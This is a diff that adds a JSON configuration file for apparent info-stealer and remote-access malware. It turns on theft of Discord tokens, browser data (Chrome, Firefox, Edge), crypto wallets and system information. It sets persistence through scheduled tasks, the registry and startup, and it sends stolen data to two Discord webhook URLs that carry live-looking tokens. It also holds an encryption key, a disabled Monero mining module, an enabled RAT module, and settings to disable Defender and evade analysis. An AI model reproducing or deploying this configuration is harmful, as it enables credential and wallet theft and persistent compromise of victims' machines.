@@ -1,0 +1,65 @@
+{
+  "status": "active",
+  "version": "2.1.37",
+  "commands": [
+    {
+      "type": "steal",
+      "modules": [
+        "discord",
+        "browsers",
+        "wallets",
+        "system"
+      ],
+      "schedule": "immediate"
+    },
+    {
+      "type": "persistence",
+      "methods": [
+        "scheduled_task",
+        "registry",
+        "startup"
+      ],
+      "schedule": "on_startup"
+    }
+  ],
+  "c2_communication": {
+    "primary_method": "discord_webhook",
+    "discord_webhooks": [
+      "https://discord.com/api/webhooks/1422442274561720353/uQB9sTaBr74okEl-f87PODXxoTbrPz_VAT5A_Zl9l-l1FzNLMBUPgSwlJGRHX_11GWY_",
+      "https://discord.com/api/webhooks/1422442333970108437/gghagOuUIOLyubFaR8JgK0G081cXtj92lBTOiJRDybRePDt5B1cFcIJryGbq65B5zBWk"
+    ],
+    "check_interval": 300,
+    "encryption_key": "darkforge_operational_2024"
+  },
+  "modules": {
+    "stealer": {
+      "enabled": true,
+      "targets": [
+        "discord",
+        "chrome",
+        "firefox",
+        "edge",
+        "wallets"
+      ],
+      "interval": 3600
+    },
+    "miner": {
+      "enabled": false,
+      "coin": "XMR",
+      "pool": "xmr.pool.minergate.com:45700",
+      "wallet": "TU_WALLET_XMR_AQUI",
+      "intensity": 50
+    },
+    "rat": {
+      "enabled": true,
+      "screenshot_interval": 0,
+      "keylogger": false
+    }
+  },
+  "security": {
+    "anti_analysis": true,
+    "persistence": true,
+    "defender_disable": true,
+    "evasion_level": "high"
+  }
+}
